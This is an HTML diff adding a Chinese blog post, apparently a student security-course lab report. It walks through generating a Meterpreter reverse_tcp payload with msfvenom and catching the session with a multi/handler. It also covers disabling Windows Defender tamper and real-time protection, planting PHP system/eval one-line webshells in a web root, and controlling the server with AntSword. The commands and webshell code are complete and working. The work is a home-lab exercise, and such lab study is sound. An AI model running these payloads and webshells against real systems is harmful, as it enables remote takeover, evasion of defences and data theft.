@@ -1,0 +1,651 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+<meta name="viewport"
+      content="width=device-width, initial-scale=1.0, maximum-scale=1.0, minimum-scale=1.0">
+<meta http-equiv="X-UA-Compatible" content="ie=edge">
+
+    <meta name="author" content="Ye HuaiCong">
+
+
+
+
+
+<title>Meterpreter 远程控制与一句话木马 | Hexo</title>
+
+
+
+    <link rel="icon" href="/%5Cdaomei-bear.ico">
+
+
+
+
+    <!-- stylesheets list from _config.yml -->
+    
+    <link rel="stylesheet" href="/css/style.css">
+    
+
+
+
+    <!-- scripts list from _config.yml -->
+    
+    <script src="/js/script.js"></script>
+    
+    <script src="/js/tocbot.min.js"></script>
+    
+
+
+
+    
+    
+        
+    
+
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+
+<body>
+    <script>
+        // this function is used to check current theme before page loaded.
+        (() => {
+            const pagebody = document.getElementsByTagName('body')[0]
+
+            function setTheme(status) {
+
+                if (status === 'dark') {
+                    window.sessionStorage.theme = 'dark'
+                    pagebody.classList.add('dark-theme');
+
+                } else if (status === 'light') {
+                    window.sessionStorage.theme = 'light'
+                    pagebody.classList.remove('dark-theme');
+                }
+            };
+
+            setTheme(window.sessionStorage.theme)
+        })();
+    </script>
+
+    <div class="wrapper">
+        <header>
+    <nav class="navbar">
+        <div class="container">
+            <div class="navbar-header header-logo"><a href="/">YHC&#39;s Blog</a></div>
+            <div class="menu navbar-right">
+                
+                <a class="menu-item" href="/archives">Posts</a>
+                
+                <a class="menu-item" href="/category">Categories</a>
+                
+                <a class="menu-item" href="/tag">Tags</a>
+                
+                <a class="menu-item" href="/about">About</a>
+                
+                
+                <input id="switch_default" type="checkbox" class="switch_default">
+                <label for="switch_default" class="toggleBtn"></label>
+            </div>
+        </div>
+    </nav>
+
+    
+    <nav class="navbar-mobile" id="nav-mobile">
+        <div class="container">
+            <div class="navbar-header">
+                <div>
+                    <a href="/">YHC&#39;s Blog</a><a id="mobile-toggle-theme">·&nbsp;Light</a>
+                </div>
+                <div class="menu-toggle" onclick="mobileBtn()">
+                    <svg class="menu-icon" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="currentColor" d="M4.5 17.27q-.213 0-.356-.145T4 16.768t.144-.356t.356-.143h15q.213 0 .356.144q.144.144.144.357t-.144.356t-.356.143zm0-4.77q-.213 0-.356-.144T4 11.999t.144-.356t.356-.143h15q.213 0 .356.144t.144.357t-.144.356t-.356.143zm0-4.77q-.213 0-.356-.143Q4 7.443 4 7.23t.144-.356t.356-.143h15q.213 0 .356.144T20 7.23t-.144.356t-.356.144z"/></svg>
+                    <svg class="close-icon" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><!-- Icon from Material Symbols Light by Google - https://github.com/google/material-design-icons/blob/master/LICENSE --><path fill="currentColor" d="m12 12.708l-5.246 5.246q-.14.14-.344.15t-.364-.15t-.16-.354t.16-.354L11.292 12L6.046 6.754q-.14-.14-.15-.344t.15-.364t.354-.16t.354.16L12 11.292l5.246-5.246q.14-.14.345-.15q.203-.01.363.15t.16.354t-.16.354L12.708 12l5.246 5.246q.14.14.15.345q.01.203-.15.363t-.354.16t-.354-.16z"/></svg>
+                </div>
+            </div>
+            <div class="menu" id="mobile-menu">
+                
+                <a class="menu-item" href="/archives">Posts</a>
+                
+                <a class="menu-item" href="/category">Categories</a>
+                
+                <a class="menu-item" href="/tag">Tags</a>
+                
+                <a class="menu-item" href="/about">About</a>
+                
+            </div>
+        </div>
+    </nav>
+
+</header>
+<script>
+    var mobileBtn = function f() {
+        var toggleMenu = document.getElementsByClassName("menu-toggle")[0];
+        var mobileMenu = document.getElementById("mobile-menu");
+        if (toggleMenu.classList.contains("active")) {
+            toggleMenu.classList.remove("active")
+            mobileMenu.classList.remove("active")
+        } else {
+            toggleMenu.classList.add("active")
+            mobileMenu.classList.add("active")
+        }
+    }
+</script>
+            <div class="main">
+                <div class="container">
+    
+    
+        <div class="post-toc">
+    <div class="tocbot-list">
+    </div>
+    <div class="tocbot-list-menu">
+        <a class="tocbot-toc-expand" onclick="expand_toc()">Expand all</a>
+        <a onclick="go_top()">Back to top</a>
+        <a onclick="go_bottom()">Go to bottom</a>
+    </div>
+</div>
+
+<script>
+    var tocbot_timer;
+    var DEPTH_MAX = 6; // 为 6 时展开所有
+    var tocbot_default_config = {
+        tocSelector: '.tocbot-list',
+        contentSelector: '.post-content',
+        headingSelector: 'h1, h2, h3, h4, h5',
+        orderedList: false,
+        scrollSmooth: true,
+        onClick: extend_click,
+    };
+
+    function extend_click() {
+        clearTimeout(tocbot_timer);
+        tocbot_timer = setTimeout(function() {
+            tocbot.refresh(obj_merge(tocbot_default_config, {
+                hasInnerContainers: true
+            }));
+        }, 420); // 这个值是由 tocbot 源码里定义的 scrollSmoothDuration 得来的
+    }
+
+    document.ready(function() {
+        tocbot.init(obj_merge(tocbot_default_config, {
+            collapseDepth: 1
+        }));
+    });
+
+    function expand_toc() {
+        var b = document.querySelector('.tocbot-toc-expand');
+        var expanded = b.getAttribute('data-expanded');
+        expanded ? b.removeAttribute('data-expanded') : b.setAttribute('data-expanded', true);
+        tocbot.refresh(obj_merge(tocbot_default_config, {
+            collapseDepth: expanded ? 1 : DEPTH_MAX
+        }));
+        b.innerText = expanded ? 'Expand all' : 'Collapse all';
+    }
+
+    function go_top() {
+        window.scrollTo(0, 0);
+    }
+
+    function go_bottom() {
+        window.scrollTo(0, document.body.scrollHeight);
+    }
+
+    function obj_merge(target, source) {
+        for (var item in source) {
+            if (source.hasOwnProperty(item)) {
+                target[item] = source[item];
+            }
+        }
+        return target;
+    }
+</script>
+    
+
+    
+    <article class="post-wrap">
+        <header class="post-header">
+            <h1 class="post-title">Meterpreter 远程控制与一句话木马</h1>
+            
+                <div class="post-meta">
+                    
+                        Author: <a itemprop="author" rel="author" href="/">Ye HuaiCong</a>
+                    
+
+                    
+                        <span class="post-time">
+                        Date: <a href="#">十一月 27, 2026&nbsp;&nbsp;22:00:00</a>
+                        </span>
+                    
+                    
+                        <span class="post-category">
+                    Category:
+                            
+                                <a href="/categories/%E4%BF%A1%E6%81%AF%E5%AE%89%E5%85%A8/">信息安全</a>
+                            
+                        </span>
+                    
+                </div>
+            
+        </header>
+
+        <div class="post-content">
+            <blockquote>
+<p><strong>作业要求</strong>：复现 PPT 第 9—10 页对被控端的控制；将生成的被控端提交微步云沙箱检测；目标网站写入一句话木马，利用蚁剑连接并控制目标网站。</p>
+<p><strong>实验主线</strong>：环境准备 → 生成被控端 → 建立监听 → 拿到会话 → 沙箱检测 → 写入木马 → 蚁剑连接</p>
+</blockquote>
+<h2 id="一、实验环境"><a href="#一、实验环境" class="headerlink" title="一、实验环境"></a>一、实验环境</h2><table>
+<thead>
+<tr>
+<th align="left">角色</th>
+<th align="left">环境</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">被控端</td>
+<td align="left">Windows 11 24H2（物理机），192.168.0.99</td>
+</tr>
+<tr>
+<td align="left">主控端 &#x2F; 目标网站</td>
+<td align="left">Kali Linux（VMware 桥接模式），192.168.0.93</td>
+</tr>
+<tr>
+<td align="left">网络</td>
+<td align="left">两台机器同处 192.168.0.0&#x2F;24 网段，互相可达</td>
+</tr>
+</tbody></table>
+<p>选桥接而不是 NAT，是因为桥接模式下 Kali 直接拿到和物理机同网段的地址，payload 里写死的 LHOST 不会因为网段隔离而失效。</p>
+<h2 id="二、Meterpreter-反向远程控制"><a href="#二、Meterpreter-反向远程控制" class="headerlink" title="二、Meterpreter 反向远程控制"></a>二、Meterpreter 反向远程控制</h2><h3 id="2-1-为什么用反向连接"><a href="#2-1-为什么用反向连接" class="headerlink" title="2.1 为什么用反向连接"></a>2.1 为什么用反向连接</h3><p>远程控制分正向和反向两种。正向连接是控制端主动去连被控端，这要求被控端有公网可达的地址和开放的端口，一旦被控端在内网、躲在 NAT 后面或者有防火墙挡着，就基本连不上。</p>
+<p>反向连接反过来：被控端运行起来之后主动去连控制端。控制端只要有一个能被访问到的地址和一个监听端口就行，被控端那边不需要开任何入站端口。所以实际渗透里基本都是用反向连接，本实验用的 <code>windows/meterpreter/reverse_tcp</code> 就是这个思路——被控端连上之后，控制端把 Meterpreter 的完整功能模块（stage）传过去，之后的操作都走这条已经建立的连接。</p>
+<h3 id="2-2-生成被控端-payload-exe"><a href="#2-2-生成被控端-payload-exe" class="headerlink" title="2.2 生成被控端 payload.exe"></a>2.2 生成被控端 payload.exe</h3><p>在 Kali 上用 msfvenom 生成：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.0.93 LPORT=5000 -f exe -o payload.exe</span><br></pre></td></tr></table></figure>
+
+<p>各参数含义：</p>
+<table>
+<thead>
+<tr>
+<th align="left">参数</th>
+<th align="left">含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left"><code>-p</code></td>
+<td align="left">指定有效载荷。<code>windows/meterpreter/reverse_tcp</code> 表示 Windows 平台、Meterpreter 载荷、TCP 反向连接</td>
+</tr>
+<tr>
+<td align="left"><code>LHOST</code></td>
+<td align="left">控制端地址，也就是 Kali 的 IP，被控端会主动来连这个地址</td>
+</tr>
+<tr>
+<td align="left"><code>LPORT</code></td>
+<td align="left">控制端监听的端口，这里用 5000</td>
+</tr>
+<tr>
+<td align="left"><code>-f exe</code></td>
+<td align="left">输出格式为 Windows 可执行文件</td>
+</tr>
+<tr>
+<td align="left"><code>-o</code></td>
+<td align="left">输出文件路径</td>
+</tr>
+</tbody></table>
+<div class="image-box">
+                <img src="/images/ch6/image1.png" alt="msfvenom 生成被控端，输出 Saved as: payload.exe" title="msfvenom 生成被控端 payload.exe" class="">
+                <p class="image-box-title">msfvenom 生成被控端 payload.exe</p>
+            </div>
+
+<p>命令输出里有几点值得注意：</p>
+<ul>
+<li><code>No encoder specified, outputting raw payload</code>——没指定编码器，所以直接输出原始载荷。这里和课件第 9 页给的命令保持一致，没有加 <code>-e</code> 编码，这样生成的样本特征最明显，后面沙箱检测也更容易出结果。</li>
+<li><code>Payload size: 355 bytes</code> 是 shellcode 本身的大小，<code>Final size of exe file: 7168 bytes</code> 是加上 PE 文件头之后的最终大小。</li>
+<li>生成的是 32 位（x86）载荷，在 64 位系统上会以 WOW64 方式运行。</li>
+</ul>
+<p>用 <code>ls -lh</code> 确认文件确实生成了：</p>
+<div class="image-box">
+                <img src="/images/ch6/image2.png" alt="ls -lh 查看 payload.exe，7.0K" title="确认 payload.exe 生成成功" class="">
+                <p class="image-box-title">确认 payload.exe 生成成功</p>
+            </div>
+
+<h3 id="2-3-搭建文件下载服务"><a href="#2-3-搭建文件下载服务" class="headerlink" title="2.3 搭建文件下载服务"></a>2.3 搭建文件下载服务</h3><p>payload 在 Kali 上，要送到物理机才能运行。这里用 Python 标准库的 http.server 在当前目录起一个静态文件服务器：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python3 -m http.server 8000</span><br></pre></td></tr></table></figure>
+
+<p>这条命令本身不执行任何攻击代码，只是把当前目录变成一个可以下载的 HTTP 服务，作用相当于一个临时的文件传输通道。</p>
+<div class="image-box">
+                <img src="/images/ch6/image3.png" alt="python3 -m http.server 8000 启动，Serving HTTP on 0.0.0.0 port 8000" title="启动文件下载服务" class="">
+                <p class="image-box-title">启动文件下载服务</p>
+            </div>
+
+<h3 id="2-4-启动主控端"><a href="#2-4-启动主控端" class="headerlink" title="2.4 启动主控端"></a>2.4 启动主控端</h3><p>另开一个终端，运行 msfconsole。msfvenom 负责”生成载荷”，msfconsole 负责”使用载荷”——加载监听器（handler）、执行利用模块、做后渗透操作，是渗透测试里最核心的交互界面。</p>
+<div class="image-box">
+                <img src="/images/ch6/image4.png" alt="msfconsole 启动完成，Metasploit v6.4.135-dev" title="启动 msfconsole" class="">
+                <p class="image-box-title">启动 msfconsole</p>
+            </div>
+
+<p>配置监听器，一共四步：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">use exploit/multi/handler                              <span class="comment"># 加载监听模块</span></span><br><span class="line"><span class="built_in">set</span> payload windows/meterpreter/reverse_tcp            <span class="comment"># 指定载荷</span></span><br><span class="line"><span class="built_in">set</span> LHOST 192.168.0.93                                 <span class="comment"># 监听地址</span></span><br><span class="line"><span class="built_in">set</span> LPORT 5000                                         <span class="comment"># 监听端口</span></span><br><span class="line">exploit                                                <span class="comment"># 开始监听</span></span><br></pre></td></tr></table></figure>
+
+<p>其中 payload、LHOST、LPORT 三项必须和 msfvenom 生成时完全一致，否则被控端连过来时对不上”暗号”，会话建不起来。</p>
+<div class="image-box">
+                <img src="/images/ch6/image5.png" alt="use exploit/multi/handler 并设置 payload、LHOST、LPORT，exploit 后输出 Started reverse TCP handler on 192.168.0.93:5000" title="配置监听器并开始监听" class="">
+                <p class="image-box-title">配置监听器并开始监听</p>
+            </div>
+
+<p>看到 <code>Started reverse TCP handler</code> 之后光标停住不动，这是正常的——handler 已经把 5000 端口绑上了，正在等被控端来连接。</p>
+<h3 id="2-5-被控端下载并运行"><a href="#2-5-被控端下载并运行" class="headerlink" title="2.5 被控端下载并运行"></a>2.5 被控端下载并运行</h3><p>在物理机浏览器地址栏输入 <code>http://192.168.0.93:8000/payload.exe</code> 下载。因为 payload.exe 是未加壳的原始载荷，Windows Defender 会直接把它当木马删掉，所以这一环节需要先关闭实时保护，并把存放目录加进排除项，否则文件一落地就消失。</p>
+<div class="image-box">
+                <img src="/images/ch6/image6.png" alt="物理机 C:payload 目录下出现 payload.exe，7.00 KB" title="payload.exe 已下载到物理机" class="">
+                <p class="image-box-title">payload.exe 已下载到物理机</p>
+            </div>
+
+<p>双击运行。<strong>运行后没有任何窗口、没有任何提示</strong>，这是正常的——Meterpreter 载荷是静默运行的，它只在后台悄悄连接控制端。</p>
+<h3 id="2-6-建立会话并验证控制"><a href="#2-6-建立会话并验证控制" class="headerlink" title="2.6 建立会话并验证控制"></a>2.6 建立会话并验证控制</h3><p>回到 Kali 的 msfconsole 终端，handler 自动输出：</p>
+<div class="image-box">
+                <img src="/images/ch6/image7.png" alt="Meterpreter session 1 opened (192.168.0.93:5000 -> 192.168.0.99:49595)" title="Meterpreter 会话建立成功" class="">
+                <p class="image-box-title">Meterpreter 会话建立成功</p>
+            </div>
+
+<p><code>Meterpreter session 1 opened (192.168.0.93:5000 -&gt; 192.168.0.99:49595)</code> 这一行说明：被控端从自己的 49595 端口主动连到了 Kali 的 5000 端口，Kali 把 stage 传过去之后会话就建好了。括号里的箭头方向正是反向连接的体现。</p>
+<p>之后在 <code>meterpreter &gt;</code> 提示符下执行命令验证控制效果：</p>
+<div class="image-box">
+                <img src="/images/ch6/image8.png" alt="sysinfo 输出被控端系统信息，getuid 返回 LAPTOP-FRDEK90UYHC，ps 列出进程" title="sysinfo / getuid / ps 的输出" class="">
+                <p class="image-box-title">sysinfo / getuid / ps 的输出</p>
+            </div>
+
+<p>从 <code>sysinfo</code> 能读出被控端的基本信息：</p>
+<ul>
+<li>主机名 <code>LAPTOP-FRDEK90U</code>，系统 Windows 11 24H2（Build 26300），64 位</li>
+<li><code>Meterpreter: x86/windows</code>——32 位载荷跑在 64 位系统上</li>
+<li><code>getuid</code> 返回 <code>LAPTOP-FRDEK90U\YHC</code>，说明当前是普通用户权限，没有提权</li>
+<li><code>ps</code> 可以列出被控端全部进程，其中能看到 payload.exe 自己</li>
+</ul>
+<p>到这一步已经能确认：可以读取被控端的系统信息、当前身份、进程列表，具备了远程控制的基本能力。</p>
+<h3 id="2-7-微步云沙箱检测"><a href="#2-7-微步云沙箱检测" class="headerlink" title="2.7 微步云沙箱检测"></a>2.7 微步云沙箱检测</h3><p>把生成的 payload.exe 提交到微步云沙箱（<a target="_blank" rel="noopener" href="https://s.threatbook.com/%EF%BC%89%E5%81%9A%E6%A3%80%E6%B5%8B%E3%80%82">https://s.threatbook.com/）做检测。</a></p>
+<div class="image-box">
+                <img src="/images/ch6/image9.png" alt="微步云沙箱报告：判定恶意、威胁分类木马、木马家族 Agent、引擎检出 11/28" title="微步云沙箱分析报告" class="">
+                <p class="image-box-title">微步云沙箱分析报告</p>
+            </div>
+
+<p>报告里的关键信息：</p>
+<table>
+<thead>
+<tr>
+<th align="left">项目</th>
+<th align="left">结果</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">判定</td>
+<td align="left">恶意</td>
+</tr>
+<tr>
+<td align="left">威胁分类</td>
+<td align="left">木马</td>
+</tr>
+<tr>
+<td align="left">木马家族</td>
+<td align="left">Agent</td>
+</tr>
+<tr>
+<td align="left">引擎检出</td>
+<td align="left">28 个引擎中 11 个报毒</td>
+</tr>
+<tr>
+<td align="left">文件类型</td>
+<td align="left">PE32 executable (GUI) Intel 80386，5 sections</td>
+</tr>
+<tr>
+<td align="left">分析环境</td>
+<td align="left">Win10（1903 64bit，Office2016）</td>
+</tr>
+<tr>
+<td align="left">SHA256</td>
+<td align="left">91b4938a46ea043dc141db8b956fa8b521423df1b18872f28ebed43798b973ba</td>
+</tr>
+<tr>
+<td align="left">MD5</td>
+<td align="left">33497d7b5a847553ede3cd3a4c271bf3</td>
+</tr>
+</tbody></table>
+<p>各引擎的报毒名也能佐证这就是 Meterpreter 载荷：</p>
+<ul>
+<li>微软（MSE）：<code>Trojan:Win32/Meterpreter.RPZ!MTB</code></li>
+<li>大蜘蛛（Dr.Web）：<code>BackDoor.Meterpreter.1462</code></li>
+<li>AVG &#x2F; Avast：<code>Win32:MsfShell-E</code></li>
+<li>卡巴斯基：<code>HEUR:Trojan.Win32.Agent.gen</code></li>
+<li>ESET：<code>a variant of Win32/Rozena.BZ trojan</code></li>
+</ul>
+<p>其中 Meterpreter、MsfShell 这两个关键词直接指向 Metasploit 的载荷，和生成时用的 <code>windows/meterpreter/reverse_tcp</code> 对得上。11&#x2F;28 的检出率不算高，原因也很清楚：没有做任何免杀处理，但同时又因为特征太明显，主流引擎基本都能认出来。</p>
+<h3 id="2-8-遇到的问题"><a href="#2-8-遇到的问题" class="headerlink" title="2.8 遇到的问题"></a>2.8 遇到的问题</h3><table>
+<thead>
+<tr>
+<th align="left">问题</th>
+<th align="left">原因</th>
+<th align="left">解决</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left"><code>msfvenom</code> 报 <code>Permission denied @ rb_sysopen - /root/payload.exe</code></td>
+<td align="left">当前用户不是 root，没有 &#x2F;root 的写权限</td>
+<td align="left">改存到当前目录，用相对路径 <code>-o payload.exe</code></td>
+</tr>
+<tr>
+<td align="left">下载到物理机的 payload.exe 一运行就提示”系统找不到指定的文件”</td>
+<td align="left">Windows Defender 实时保护把文件删了</td>
+<td align="left">先关”篡改防护”，再关”实时保护”，并把存放目录加入排除项</td>
+</tr>
+<tr>
+<td align="left">关掉实时保护后开关自动弹回</td>
+<td align="left">篡改防护没关</td>
+<td align="left">篡改防护必须第一个关</td>
+</tr>
+<tr>
+<td align="left"><code>Add-MpPreference</code> 报”你的权限不足”</td>
+<td align="left">PowerShell 不是管理员身份</td>
+<td align="left">右键以管理员身份运行</td>
+</tr>
+</tbody></table>
+<h2 id="三、一句话木马与蚁剑"><a href="#三、一句话木马与蚁剑" class="headerlink" title="三、一句话木马与蚁剑"></a>三、一句话木马与蚁剑</h2><h3 id="3-1-实验思路"><a href="#3-1-实验思路" class="headerlink" title="3.1 实验思路"></a>3.1 实验思路</h3><p>课件第 6、7 页给的一句话木马是 system 型：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span> <span class="title function_ invoke__">system</span>(<span class="variable">$_REQUEST</span>[<span class="string">&#x27;cmd&#x27;</span>]);<span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>它的原理很直接：<code>$_REQUEST[&#39;cmd&#39;]</code> 把 URL 里 <code>cmd</code> 参数的值取出来，<code>system()</code> 把这个值当成系统命令执行并把结果输出到页面上。所以访问 <code>shell.php?cmd=ifconfig</code>，服务器就会执行 ifconfig 并把结果吐出来。</p>
+<p>但这里有个坑：<strong>蚁剑连不上 system 型的木马。</strong></p>
+<p>蚁剑（以及老一代的菜刀）的工作方式是把一段 PHP 代码 POST 给木马，然后靠 <code>eval()</code> 把这段代码执行掉，从而实现文件管理、终端等复杂功能。而 <code>system()</code> 是把收到的内容交给操作系统的 shell 去执行，PHP 代码到了 <code>/bin/sh</code> 手里只会报语法错误。所以用 system 型木马填密码 <code>cmd</code> 是连不上的。</p>
+<p>蚁剑标准的一句话木马是 eval 型：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span> @<span class="keyword">eval</span>(<span class="variable">$_POST</span>[<span class="string">&#x27;ant&#x27;</span>]);<span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>密码就是括号里的参数名 <code>ant</code>。</p>
+<p>所以这次实验放了两个文件，各司其职：<code>shell.php</code>（system 型）用来在浏览器里验证命令执行，对应课件第 7 页的小实验；<code>ant.php</code>（eval 型）用来给蚁剑连接。这样作业里”写入一句话木马”和”利用蚁剑连接”两条要求都能覆盖到。</p>
+<h3 id="3-2-启动-Apache"><a href="#3-2-启动-Apache" class="headerlink" title="3.2 启动 Apache"></a>3.2 启动 Apache</h3><p>Kali 自带 Apache，网站根目录是 <code>/var/www/html</code>。启动服务并确认 80 端口已经在监听：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> systemctl start apache2</span><br><span class="line">ss -tlnp | grep 80</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/ch6/image10.png" alt="systemctl start apache2 后 ss -tlnp 显示 80 端口 LISTEN" title="Apache 启动成功" class="">
+                <p class="image-box-title">Apache 启动成功</p>
+            </div>
+
+<h3 id="3-3-写入一句话木马"><a href="#3-3-写入一句话木马" class="headerlink" title="3.3 写入一句话木马"></a>3.3 写入一句话木马</h3><p>用 <code>tee</code> 配合 here-document 写文件，注意 <code>&lt;&lt;&#39;EOF&#39;</code> 里的单引号不能省——它能防止 shell 对 <code>$</code> 和 <code>?</code> 做变量展开，否则 PHP 代码会被先解释一遍再写进去。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> <span class="built_in">tee</span> /var/www/html/shell.php &lt;&lt;<span class="string">&#x27;EOF&#x27;</span></span><br><span class="line">&lt;?php system(<span class="variable">$_REQUEST</span>[<span class="string">&#x27;cmd&#x27;</span>]);?&gt;</span><br><span class="line">EOF</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/ch6/image11.png" alt="sudo tee 写入 shell.php，内容为 system($_REQUEST['cmd'])" title="写入 shell.php（system 型）" class="">
+                <p class="image-box-title">写入 shell.php（system 型）</p>
+            </div>
+
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> <span class="built_in">tee</span> /var/www/html/ant.php &lt;&lt;<span class="string">&#x27;EOF&#x27;</span></span><br><span class="line">&lt;?php @<span class="built_in">eval</span>(<span class="variable">$_POST</span>[<span class="string">&#x27;ant&#x27;</span>]);?&gt;</span><br><span class="line">EOF</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/ch6/image12.png" alt="sudo tee 写入 ant.php，内容为 eval($_POST['ant'])" title="写入 ant.php（eval 型）" class="">
+                <p class="image-box-title">写入 ant.php（eval 型）</p>
+            </div>
+
+<p>写入完成后列目录并查看文件内容，确认两个文件都在、代码也没写错：</p>
+<div class="image-box">
+                <img src="/images/ch6/image13.png" alt="ls -lh /var/www/html/ 目录列表，cat 查看 shell.php 与 ant.php 内容" title="确认两个木马写入成功" class="">
+                <p class="image-box-title">确认两个木马写入成功</p>
+            </div>
+
+<p>从 <code>ls -lh</code> 的输出能看到 <code>shell.php</code>（34 字节）和 <code>ant.php</code>（30 字节）都在，属主是 root、权限 644，Apache 的 www-data 用户有读权限，足够解析执行。</p>
+<h3 id="3-4-验证木马可用"><a href="#3-4-验证木马可用" class="headerlink" title="3.4 验证木马可用"></a>3.4 验证木马可用</h3><p>先在物理机浏览器打开 <code>http://192.168.0.93/</code>，确认网站本身是通的：</p>
+<div class="image-box">
+                <img src="/images/ch6/image14.png" alt="浏览器访问 192.168.0.93，显示 Apache2 Debian Default Page" title="网站正常访问" class="">
+                <p class="image-box-title">网站正常访问</p>
+            </div>
+
+<p>再访问 <code>http://192.168.0.93/shell.php?cmd=ifconfig</code>：</p>
+<div class="image-box">
+                <img src="/images/ch6/image15.png" alt="访问 shell.php?cmd=ifconfig，页面返回 Kali 网卡信息，eth0 inet 192.168.0.93" title="一句话木马执行命令成功" class="">
+                <p class="image-box-title">一句话木马执行命令成功</p>
+            </div>
+
+<p>页面直接返回了 Kali 的网卡信息，其中 <code>eth0: ... inet 192.168.0.93</code> 就是这台服务器自己的地址。这说明一句话木马已经生效——<strong>现在可以通过 URL 参数让服务器执行任意系统命令</strong>，Kali 这台机器已经成了”目标网站”。</p>
+<p>URL 里问号后面的部分就是传给服务器的参数，<code>cmd</code> 是参数名、<code>ifconfig</code> 是参数值，多个参数之间用 <code>&amp;</code> 分隔，和平时见到的 <code>login?username=admin&amp;password=123</code> 是一回事。</p>
+<p>最后访问 <code>http://192.168.0.93/ant.php</code>：</p>
+<div class="image-box">
+                <img src="/images/ch6/image16.png" alt="访问 ant.php，页面返回空白" title="ant.php 返回空白页面" class="">
+                <p class="image-box-title">ant.php 返回空白页面</p>
+            </div>
+
+<p>空白页面是正常的。它不返回内容，但 PHP 成功解析了这个文件（如果没解析，浏览器会直接把 PHP 源码显示出来）。只有 PHP 正常解析，蚁剑发过去的 POST 请求才会被 <code>eval()</code> 执行。</p>
+<h3 id="3-5-用蚁剑连接"><a href="#3-5-用蚁剑连接" class="headerlink" title="3.5 用蚁剑连接"></a>3.5 用蚁剑连接</h3><p>蚁剑用的是 v2.1.16 版本，从 GitHub 下载加载器（AntSword-Loader v4.0.3）后初始化工作目录即可启动。</p>
+<div class="image-box">
+                <img src="/images/ch6/image17.png" alt="中国蚁剑主界面，数据管理为空" title="蚁剑主界面" class="">
+                <p class="image-box-title">蚁剑主界面</p>
+            </div>
+
+<p>在左侧数据管理区域右键 → 添加数据，填入连接信息：</p>
+<table>
+<thead>
+<tr>
+<th align="left">字段</th>
+<th align="left">内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">URL 地址</td>
+<td align="left"><code>http://192.168.0.93/ant.php</code></td>
+</tr>
+<tr>
+<td align="left">连接密码</td>
+<td align="left"><code>ant</code></td>
+</tr>
+<tr>
+<td align="left">连接类型</td>
+<td align="left">PHP</td>
+</tr>
+<tr>
+<td align="left">编码器</td>
+<td align="left">base64</td>
+</tr>
+</tbody></table>
+<p>密码必须和 <code>ant.php</code> 里 <code>$_POST[&#39;ant&#39;]</code> 的参数名一致，填成 <code>cmd</code> 是连不上的。</p>
+<div class="image-box">
+                <img src="/images/ch6/image18.png" alt="蚁剑数据管理中出现一条记录，URL 为 http://192.168.0.93/ant.php，IP 192.168.0.93" title="数据添加完成" class="">
+                <p class="image-box-title">数据添加完成</p>
+            </div>
+
+<p>双击这条数据发起连接：</p>
+<div class="image-box">
+                <img src="/images/ch6/image19.png" alt="蚁剑连接成功，左侧目录树显示 /var/www/html，右侧列出 11 个文件，含 ant.php 与 shell.php" title="连接成功，拿到文件管理权限" class="">
+                <p class="image-box-title">连接成功，拿到文件管理权限</p>
+            </div>
+
+<p>连接成功。左侧目录树能看到服务器的文件结构，右侧文件列表是 <code>/var/www/html</code> 下的 11 个文件，其中包括本次写入的 <code>ant.php</code>（30 b）和 <code>shell.php</code>（34 b）。到这里蚁剑已经拿到了服务器的文件管理权限，可以在图形界面里浏览、编辑、上传、下载文件，也可以打开虚拟终端执行系统命令。</p>
+<h3 id="3-6-遇到的问题"><a href="#3-6-遇到的问题" class="headerlink" title="3.6 遇到的问题"></a>3.6 遇到的问题</h3><table>
+<thead>
+<tr>
+<th align="left">问题</th>
+<th align="left">原因</th>
+<th align="left">解决</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">蚁剑加载器初始化时提示”代码解压出错”</td>
+<td align="left">加载器自带的解压库处理 GitHub 源码包时出错</td>
+<td align="left">手动把 <code>antSword-master.zip</code> 解压到工作目录；加载器检测到目录下已有 <code>package.json</code>（name 为 antsword）就会跳过下载和解压，直接启动</td>
+</tr>
+<tr>
+<td align="left">初始化完成后没有出现主界面</td>
+<td align="left">加载器初始化成功后会把工作目录写进 <code>resources\.antSword.json</code>，然后自己退出</td>
+<td align="left">再启动一次加载器，它读到配置后就会加载核心程序</td>
+</tr>
+<tr>
+<td align="left">找不到”添加数据”入口</td>
+<td align="left">右侧的”添加”是添加分类用的</td>
+<td align="left">在左侧数据管理空白处点右键，菜单里才有”添加数据”</td>
+</tr>
+</tbody></table>
